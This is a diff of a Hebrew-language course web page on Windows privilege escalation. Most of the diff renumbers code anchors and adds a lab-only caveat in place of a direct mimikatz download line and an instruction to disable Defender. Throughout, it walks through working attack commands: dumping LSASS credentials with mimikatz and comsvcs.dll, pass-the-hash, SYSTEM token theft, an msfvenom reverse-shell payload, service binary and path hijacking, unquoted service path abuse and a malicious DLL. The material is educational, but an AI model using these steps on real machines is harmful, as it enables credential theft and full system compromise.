@@ -2929,21 +2929,20 @@
 <h4 id="-lsass"><strong>גניבת סיסמאות והאשים מ-LSASS</strong><a class="headerlink" href="#-lsass" title="Permanent link">&para;</a></h4>
 <p>הprocess הLSASS (Local Security Authority Subsystem Service) הוא process בWindows ששומר בזיכרון מידע על כניסות משתמשים- כלומר, אם יש לנו גישה לקבל תמונה מהזכרון של הprocess (דאמפ)- נוכל לשלוף ממנו סיסמאות של משתמשים והאשים.</p>
 <h5 id="mimikatz"><strong>שליפת סיסמאות עם Mimikatz</strong><a class="headerlink" href="#mimikatz" title="Permanent link">&para;</a></h5>
-<p>הכלי Mimikatz מאפשר לנו לשלוף סיסמאות בטקסט גלוי מ-LSASS אם יש לנו הרשאות מתאימות.</p>
-<p>התקינו אותו:<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="nb">Invoke-WebRequest</span> <span class="n">-Uri</span> <span class="s2">"https://github.com/gentilkiwi/mimikatz/releases/latest/download/mimikatz.exe"</span> <span class="n">-OutFile</span> <span class="s2">"mimikatz.exe"</span>
-</code></pre></div><br />
-שימו לב, שהאנטיווירוס של ווינדוס- דפנדר קופץ על הכלי, אז כבו אותו. </p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a><span class="n">mimikatz</span><span class="p">.</span><span class="n">exe</span> <span class="s2">"privilege::debug"</span> <span class="s2">"sekurlsa::logonpasswords"</span> <span class="n">exit</span>
+<p>הכלי Mimikatz מאפשר לנו לשלוף סיסמאות בטקסט גלוי מ-LSASS אם יש לנו הרשאות מתאימות (לשימוש בסביבת מעבדה מאושרת בלבד).</p>
+<p>ניתן להוריד את הגרסה הרשמית (ארכיון <code>mimikatz_trunk.zip</code> הכולל תיקיות <code>x64</code> ו-<code>Win32</code>) מתוך עמוד ה-Releases הרשמי ב-GitHub:<br />
+<a href="https://github.com/gentilkiwi/mimikatz/releases">https://github.com/gentilkiwi/mimikatz/releases</a></p>
+<p>שימו לב שהאנטיווירוס של Windows (Defender) מזהה את הכלי וחוסם אותו, ולכן יש לבצע תרגול אך ורק במכונת מעבדה מבודדת.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="n">mimikatz</span><span class="p">.</span><span class="n">exe</span> <span class="s2">"privilege::debug"</span> <span class="s2">"sekurlsa::logonpasswords"</span> <span class="n">exit</span>
 </code></pre></div>
 <p>הפקודה <code>sekurlsa::logonpasswords</code> תציג את כל הסיסמאות וההאשים השמורים בזיכרון.</p>
 <h5 id="dump-hashes">ה<strong>Dump של Hashes מהמערכת</strong><a class="headerlink" href="#dump-hashes" title="Permanent link">&para;</a></h5>
 <p>אם אין לנו אפשרות להריץ Mimikatz ישירות, ניתן ליצור Dump של LSASS ולהוציא ממנו מידע מאוחר יותר:</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="n">tasklist</span> <span class="p">/</span><span class="n">fi</span> <span class="s2">"imagename eq lsass.exe"</span>
-<a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a><span class="n">rundll32</span><span class="p">.</span><span class="n">exe</span> <span class="n">comsvcs</span><span class="p">.</span><span class="n">dll</span><span class="p">,</span> <span class="n">MiniDump</span> <span class="p">&lt;</span><span class="n">PID</span><span class="p">&gt;</span> <span class="n">C</span><span class="p">:\</span><span class="n">lsass</span><span class="p">.</span><span class="n">dmp</span> <span class="n">full</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a><span class="n">tasklist</span> <span class="p">/</span><span class="n">fi</span> <span class="s2">"imagename eq lsass.exe"</span>
+<a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a><span class="n">rundll32</span><span class="p">.</span><span class="n">exe</span> <span class="n">comsvcs</span><span class="p">.</span><span class="n">dll</span><span class="p">,</span> <span class="n">MiniDump</span> <span class="p">&lt;</span><span class="n">PID</span><span class="p">&gt;</span> <span class="n">C</span><span class="p">:\</span><span class="n">lsass</span><span class="p">.</span><span class="n">dmp</span> <span class="n">full</span>
 </code></pre></div>
 <p>ואז לנתח את ה-Dump עם Mimikatz:</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="n">mimikatz</span><span class="p">.</span><span class="n">exe</span> <span class="s2">"sekurlsa::minidump C:\lsass.dmp"</span> <span class="s2">"sekurlsa::logonpasswords"</span> <span class="n">exit</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="n">mimikatz</span><span class="p">.</span><span class="n">exe</span> <span class="s2">"sekurlsa::minidump C:\lsass.dmp"</span> <span class="s2">"sekurlsa::logonpasswords"</span> <span class="n">exit</span>
 </code></pre></div>
 <h4 id="pass-the-hash-pth">מתקפת <strong>Pass-the-Hash (PTH)</strong><a class="headerlink" href="#pass-the-hash-pth" title="Permanent link">&para;</a></h4>
 <p>אם הצלחנו לגנוב את ה-NTLM hash של משתמש, ניתן להשתמש בו לאימות במקום הסיסמה. <br />
@@ -2958,81 +2957,81 @@
 <p>אם הצלחת לבצע PTH למשתמש אדמיניסטרטור, אבל אתה עדיין לא <code>SYSTEM</code>, אתה יכול להשתמש ב-<strong>Token Impersonation</strong> כדי להסלים עוד שלב. הנה איך:</p>
 <h4 id="1-process"><strong>1. הפעלת process חדש עם הרשאות גבוהות</strong><a class="headerlink" href="#1-process" title="Permanent link">&para;</a></h4>
 <p>אם יש לך PTH למשתמש אדמין, אתה יכול להפעיל <code>cmd.exe</code> בתורו דרך Mimikatz:</p>
-<p><div class="highlight"><pre><span></span><code><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a>sekurlsa::pth /user:Administrator /domain:MYDOMAIN /ntlm:HASH /run:cmd.exe
+<p><div class="highlight"><pre><span></span><code><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a>sekurlsa::pth /user:Administrator /domain:MYDOMAIN /ntlm:HASH /run:cmd.exe
 </code></pre></div><br />
 נהדר, דרך הפקודה למעלה השתמשנו בhash כדי לעשות pth בשביל ליצור process עם משתמש  Administrator שיש לנו את הhash שלו.<br />
 <strong>אבל עדיין נהיה מוגבלים!</strong><br />
 כדי לקבל שליטה מלאה מקומית (ולא רק ברשת), צריך <strong>לגנוב טוקן של process קיים</strong>.</p>
 <h4 id="2-process-token-stealing"><strong>2. גניבת טוקן של process גבוה (Token Stealing)</strong><a class="headerlink" href="#2-process-token-stealing" title="Permanent link">&para;</a></h4>
 <p>אם אתם כבר משתמש עם הרשאות גבוהות (כגון אדמין מקומי), תוכל להשתמש ב-Mimikatz כדי להתחזות (impersonate) לprocess אחר שרץ בתור SYSTEM:</p>
-<p><div class="highlight"><pre><span></span><code><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a>privilege::debug
-<a id="__codelineno-5-2" name="__codelineno-5-2" href="#__codelineno-5-2"></a>token::elevate
+<p><div class="highlight"><pre><span></span><code><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a>privilege::debug
+<a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a>token::elevate
 </code></pre></div><br />
 הפעולה תחפש בעצמה טוקנים של processes שאתם יכולים להתחזות אליהם, ותתחזה.</p>
 <p>תוכלו גם לראות טוקנים זמינים במערכת באמצעות<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="n">mimikatz</span><span class="p">.</span><span class="n">exe</span> <span class="s2">"privilege::debug"</span> <span class="s2">"token::list"</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="n">mimikatz</span><span class="p">.</span><span class="n">exe</span> <span class="s2">"privilege::debug"</span> <span class="s2">"token::list"</span>
 </code></pre></div><br />
 ואז ניתן לחפש process עם הרשאות גבוהות עם טוקן, הריצו token::steal בmimikatz לגנוב את הטוקן שלו.<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>```mimikatz
-<a id="__codelineno-7-2" name="__codelineno-7-2" href="#__codelineno-7-2"></a>token::steal /pid:1234
+<div class="highlight"><pre><span></span><code><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a>```mimikatz
+<a id="__codelineno-6-2" name="__codelineno-6-2" href="#__codelineno-6-2"></a>token::steal /pid:1234
 </code></pre></div></p>
 <p>(כאשר <code>1234</code> הוא ה-PID של process שרץ תחת SYSTEM, כמו <code>winlogon.exe</code> או <code>services.exe</code>).</p>
 <h4 id="3-process-system"><strong>3. הפעלת process חדש עם הרשאות SYSTEM</strong><a class="headerlink" href="#3-process-system" title="Permanent link">&para;</a></h4>
 <p>לאחר שגנבתם את הטוקן של משתמש SYSTEM, תוכלו להריץ:</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a>process::create /cmd:"cmd.exe"
+<div class="highlight"><pre><span></span><code><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>process::create /cmd:"cmd.exe"
 </code></pre></div>
 <p>וזה יפתח לכם <code>cmd.exe</code> עם הרשאות SYSTEM.</p>
 <h4 id="windows"><strong>מה זה שירותי Windows, ואיך ניתן לנצל אותם להעלאת הרשאות?</strong><a class="headerlink" href="#windows" title="Permanent link">&para;</a></h4>
 <p>שירותי Windows הם processes שרצים ברקע עם הרשאות שונות, לעיתים קרובות כ-<strong>SYSTEM</strong>. אם שירות מוגדר בצורה לא מאובטחת, ניתן לנצל זאת להשגת הרשאות גבוהות יותר.</p>
 <h4 id="_1"><strong>בדיקת שירותים פגיעים</strong><a class="headerlink" href="#_1" title="Permanent link">&para;</a></h4>
 <p>כדי לראות אילו שירותים רצים כ-SYSTEM, נשתמש בפקודה הבאה:</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="n">wmic</span> <span class="n">service</span> <span class="n">get</span> <span class="n">name</span><span class="p">,</span><span class="n">displayname</span><span class="p">,</span><span class="n">startmode</span> <span class="p">|</span> <span class="n">findstr</span> <span class="s2">"Auto"</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="n">wmic</span> <span class="n">service</span> <span class="n">get</span> <span class="n">name</span><span class="p">,</span><span class="n">displayname</span><span class="p">,</span><span class="n">startmode</span> <span class="p">|</span> <span class="n">findstr</span> <span class="s2">"Auto"</span>
 </code></pre></div>
 <p>או נשתמש ב-PowerShell:</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="nb">Get-WmiObject</span> <span class="n">Win32_Service</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="p">{</span> <span class="nv">$_</span><span class="p">.</span><span class="n">StartMode</span> <span class="o">-eq</span> <span class="s2">"Auto"</span> <span class="o">-and</span> <span class="nv">$_</span><span class="p">.</span><span class="n">State</span> <span class="o">-eq</span> <span class="s2">"Running"</span> <span class="p">}</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">DisplayName</span><span class="p">,</span> <span class="n">Name</span><span class="p">,</span> <span class="n">PathName</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="nb">Get-WmiObject</span> <span class="n">Win32_Service</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="p">{</span> <span class="nv">$_</span><span class="p">.</span><span class="n">StartMode</span> <span class="o">-eq</span> <span class="s2">"Auto"</span> <span class="o">-and</span> <span class="nv">$_</span><span class="p">.</span><span class="n">State</span> <span class="o">-eq</span> <span class="s2">"Running"</span> <span class="p">}</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">DisplayName</span><span class="p">,</span> <span class="n">Name</span><span class="p">,</span> <span class="n">PathName</span>
 </code></pre></div>
 <p>אחת הדרכים להתעלק על שירותים, היא לחפש האם יש לנו הרשאות כתיבה ל שהpath של הקובץ הרצה ששירות מריץ.<br />
 אם כן, נוכל להחליף את הקובץ בכלי שלנו, ואז לאתחל את השירות.<br />
 הריצו:<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>icacls "C:\Path\To\Service.exe"
+<div class="highlight"><pre><span></span><code><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a>icacls "C:\Path\To\Service.exe"
 </code></pre></div><br />
 על קובץ הרצת השירות.</p>
 <p>אם יש לך הרשאות כתיבה על קובץ השירות (<code>Service.exe</code>), פשוט <strong>תחליף אותו בקובץ זדוני</strong>, לדוגמה, <code>reverse shell</code>.</p>
 <h4 id="_2"><strong>יצירת קובץ זדוני</strong><a class="headerlink" href="#_2" title="Permanent link">&para;</a></h4>
 <p>ניתן להשתמש ב-MSFVenom (כלי שיודע לג'נרט כלים של Metasploit) ליצירת <code>reverse shell</code>:<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>`msfvenom -p windows/x64/shell_reverse_tcp LHOST=YourIP LPORT=4444 -f exe &gt; evil.exe`
+<div class="highlight"><pre><span></span><code><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>`msfvenom -p windows/x64/shell_reverse_tcp LHOST=YourIP LPORT=4444 -f exe &gt; evil.exe`
 </code></pre></div><br />
 ואז ניתן להפעיל את השירות מחדש:<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a>sc stop ServiceName
-<a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a>sc start ServiceName
+<div class="highlight"><pre><span></span><code><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>sc stop ServiceName
+<a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a>sc start ServiceName
 </code></pre></div><br />
 השירות ירוץ כ-<strong>SYSTEM</strong>, וכתוצאה מכך גם הקובץ שהרצת!</p>
 <p>עוד דרך, היא שינוי של הנתיב עצמו שמכוון לקובץ הרצה של השירות.<br />
 לפעמים אין לך הרשאות על הקובץ עצמו, אבל אתה יכול לשנות את ה-<strong>נתיב שלו</strong>.<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a>sc config ServiceName binPath= "C:\Path\To\evil.exe"
+<div class="highlight"><pre><span></span><code><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a>sc config ServiceName binPath= "C:\Path\To\evil.exe"
 </code></pre></div><br />
 ואז הפעל מחדש את השירות:<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-15-1" name="__codelineno-15-1" href="#__codelineno-15-1"></a>sc stop ServiceName
-<a id="__codelineno-15-2" name="__codelineno-15-2" href="#__codelineno-15-2"></a>sc start ServiceName
+<div class="highlight"><pre><span></span><code><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a>sc stop ServiceName
+<a id="__codelineno-14-2" name="__codelineno-14-2" href="#__codelineno-14-2"></a>sc start ServiceName
 </code></pre></div></p>
 <h3 id="unquoted-service-path"><strong>Unquoted Service Path</strong><a class="headerlink" href="#unquoted-service-path" title="Permanent link">&para;</a></h3>
 <p>אם נתיב הקובץ של השירות אינו מוקף במרכאות (<code>""</code>), ניתן להכניס קובץ זדוני במסלול החיפוש של Windows.</p>
 <h4 id="_3"><strong>בדיקת שירותים עם נתיב לא מצוטט</strong><a class="headerlink" href="#_3" title="Permanent link">&para;</a></h4>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-16-1" name="__codelineno-16-1" href="#__codelineno-16-1"></a><span class="n">wmic</span> <span class="n">service</span> <span class="n">get</span> <span class="n">name</span><span class="p">,</span><span class="n">displayname</span><span class="p">,</span><span class="n">pathname</span> <span class="p">|</span> <span class="n">findstr</span> <span class="p">/</span><span class="n">i</span> <span class="p">/</span><span class="n">v</span> <span class="s2">"C:\Windows"</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-15-1" name="__codelineno-15-1" href="#__codelineno-15-1"></a><span class="n">wmic</span> <span class="n">service</span> <span class="n">get</span> <span class="n">name</span><span class="p">,</span><span class="n">displayname</span><span class="p">,</span><span class="n">pathname</span> <span class="p">|</span> <span class="n">findstr</span> <span class="p">/</span><span class="n">i</span> <span class="p">/</span><span class="n">v</span> <span class="s2">"C:\Windows"</span>
 </code></pre></div>
 <p>אם נמצא שירות עם נתיב כמו:</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-17-1" name="__codelineno-17-1" href="#__codelineno-17-1"></a>C:\Program Files\Vulnerable Service\service.exe
+<div class="highlight"><pre><span></span><code><a id="__codelineno-16-1" name="__codelineno-16-1" href="#__codelineno-16-1"></a>C:\Program Files\Vulnerable Service\service.exe
 </code></pre></div>
 <p>אז Windows תחפש קובץ <strong>service.exe</strong> בכל תיקיה בדרך (למשל, <code>C:\Program.exe</code>), ונוכל ליצור קובץ זדוני.</p>
 <h4 id="exploit-unquoted-service-path"><strong>הexploit Unquoted Service Path</strong><a class="headerlink" href="#exploit-unquoted-service-path" title="Permanent link">&para;</a></h4>
 <ol>
 <li>יוצרים קובץ הפעלה זדוני (<code>malicious.exe</code>):</li>
 </ol>
-<p><div class="highlight"><pre><span></span><code><a id="__codelineno-18-1" name="__codelineno-18-1" href="#__codelineno-18-1"></a><span class="nb">echo </span><span class="s2">"evil code"</span> <span class="p">&gt;</span> <span class="s2">"C:\Program.exe"</span>
+<p><div class="highlight"><pre><span></span><code><a id="__codelineno-17-1" name="__codelineno-17-1" href="#__codelineno-17-1"></a><span class="nb">echo </span><span class="s2">"evil code"</span> <span class="p">&gt;</span> <span class="s2">"C:\Program.exe"</span>
 </code></pre></div><br />
 (כמובן שגם פה תוכלו לשים כל כלי שתבחרו, גם msfvenom.exe)<br />
 2. מפעילים מחדש את השירות:</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-19-1" name="__codelineno-19-1" href="#__codelineno-19-1"></a><span class="n">net</span> <span class="n">stop</span> <span class="s2">"Vulnerable Service"</span> <span class="p">&amp;&amp;</span> <span class="n">net</span> <span class="nb">start </span><span class="s2">"Vulnerable Service"</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-18-1" name="__codelineno-18-1" href="#__codelineno-18-1"></a><span class="n">net</span> <span class="n">stop</span> <span class="s2">"Vulnerable Service"</span> <span class="p">&amp;&amp;</span> <span class="n">net</span> <span class="nb">start </span><span class="s2">"Vulnerable Service"</span>
 </code></pre></div>
 <p>השירות יריץ את הקובץ <code>C:\Program.exe</code> כ-SYSTEM.</p>
 <h3 id="dll-hijacking-windows">תקיפת <strong>DLL Hijacking בשירותי Windows</strong><a class="headerlink" href="#dll-hijacking-windows" title="Permanent link">&para;</a></h3>
@@ -3046,17 +3045,17 @@
 </ol>
 <h4 id="dll"><strong>יצירת DLL זדוני והחדרתו</strong><a class="headerlink" href="#dll" title="Permanent link">&para;</a></h4>
 <p>ב-PowerShell נוכל לכתוב סקריפט C# שיוצר DLL שמריץ cmd בmain function ואז לקמפל אותו לdll.<br />
-<div class="highlight"><pre><span></span><code><a id="__codelineno-20-1" name="__codelineno-20-1" href="#__codelineno-20-1"></a><span class="nv">$code</span> <span class="p">=</span> <span class="sh">@"</span>
-<a id="__codelineno-20-2" name="__codelineno-20-2" href="#__codelineno-20-2"></a><span class="sh">using System;</span>
-<a id="__codelineno-20-3" name="__codelineno-20-3" href="#__codelineno-20-3"></a><span class="sh">using System.Runtime.InteropServices;</span>
-<a id="__codelineno-20-4" name="__codelineno-20-4" href="#__codelineno-20-4"></a><span class="sh">public class Test {</span>
-<a id="__codelineno-20-5" name="__codelineno-20-5" href="#__codelineno-20-5"></a><span class="sh">    public static void Entry() {</span>
-<a id="__codelineno-20-6" name="__codelineno-20-6" href="#__codelineno-20-6"></a><span class="sh">        System.Diagnostics.Process.Start("cmd.exe");</span>
-<a id="__codelineno-20-7" name="__codelineno-20-7" href="#__codelineno-20-7"></a><span class="sh">    }</span>
-<a id="__codelineno-20-8" name="__codelineno-20-8" href="#__codelineno-20-8"></a><span class="sh">}</span>
-<a id="__codelineno-20-9" name="__codelineno-20-9" href="#__codelineno-20-9"></a><span class="sh">"@</span>
-<a id="__codelineno-20-10" name="__codelineno-20-10" href="#__codelineno-20-10"></a><span class="nb">Add-Type</span> <span class="n">-TypeDefinition</span> <span class="nv">$code</span> <span class="n">-Language</span> <span class="n">CSharp</span>
-<a id="__codelineno-20-11" name="__codelineno-20-11" href="#__codelineno-20-11"></a><span class="no">[System.Reflection.Assembly]</span><span class="p">::</span><span class="n">Load</span><span class="p">(</span><span class="nv">$code</span><span class="p">).</span><span class="n">Entry</span><span class="p">()</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-19-1" name="__codelineno-19-1" href="#__codelineno-19-1"></a><span class="nv">$code</span> <span class="p">=</span> <span class="sh">@"</span>
+<a id="__codelineno-19-2" name="__codelineno-19-2" href="#__codelineno-19-2"></a><span class="sh">using System;</span>
+<a id="__codelineno-19-3" name="__codelineno-19-3" href="#__codelineno-19-3"></a><span class="sh">using System.Runtime.InteropServices;</span>
+<a id="__codelineno-19-4" name="__codelineno-19-4" href="#__codelineno-19-4"></a><span class="sh">public class Test {</span>
+<a id="__codelineno-19-5" name="__codelineno-19-5" href="#__codelineno-19-5"></a><span class="sh">    public static void Entry() {</span>
+<a id="__codelineno-19-6" name="__codelineno-19-6" href="#__codelineno-19-6"></a><span class="sh">        System.Diagnostics.Process.Start("cmd.exe");</span>
+<a id="__codelineno-19-7" name="__codelineno-19-7" href="#__codelineno-19-7"></a><span class="sh">    }</span>
+<a id="__codelineno-19-8" name="__codelineno-19-8" href="#__codelineno-19-8"></a><span class="sh">}</span>
+<a id="__codelineno-19-9" name="__codelineno-19-9" href="#__codelineno-19-9"></a><span class="sh">"@</span>
+<a id="__codelineno-19-10" name="__codelineno-19-10" href="#__codelineno-19-10"></a><span class="nb">Add-Type</span> <span class="n">-TypeDefinition</span> <span class="nv">$code</span> <span class="n">-Language</span> <span class="n">CSharp</span>
+<a id="__codelineno-19-11" name="__codelineno-19-11" href="#__codelineno-19-11"></a><span class="no">[System.Reflection.Assembly]</span><span class="p">::</span><span class="n">Load</span><span class="p">(</span><span class="nv">$code</span><span class="p">).</span><span class="n">Entry</span><span class="p">()</span>
 </code></pre></div></p>
 <p>ושומרים את הקובץ כ- <code>evil.dll</code> ואז מניחים אותו בתיקיה השירות.</p>
 <p>בהרצאה הבאה אמשיך להציג עוד שיטות מעולות להסלמת הרשאות.</p>
@@ -3080,7 +3079,7 @@
     <span class="md-icon" title="עדכון אחרון">
       <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M21 13.1c-.1 0-.3.1-.4.2l-1 1 2.1 2.1 1-1c.2-.2.2-.6 0-.8l-1.3-1.3c-.1-.1-.2-.2-.4-.2m-1.9 1.8-6.1 6V23h2.1l6.1-6.1zM12.5 7v5.2l4 2.4-1 1L11 13V7zM11 21.9c-5.1-.5-9-4.8-9-9.9C2 6.5 6.5 2 12 2c5.3 0 9.6 4.1 10 9.3-.3-.1-.6-.2-1-.2s-.7.1-1 .2C19.6 7.2 16.2 4 12 4c-4.4 0-8 3.6-8 8 0 4.1 3.1 7.5 7.1 7.9l-.1.2z"/></svg>
     </span>
-    <span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-iso_datetime" title="4 בדצמבר 2026 16:16:23 UTC">2026-12-04 16:16:23</span>
+    <span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-iso_datetime" title="4 בדצמבר 2026 16:57:35 UTC">2026-12-04 16:57:35</span>
   </span>
 
     
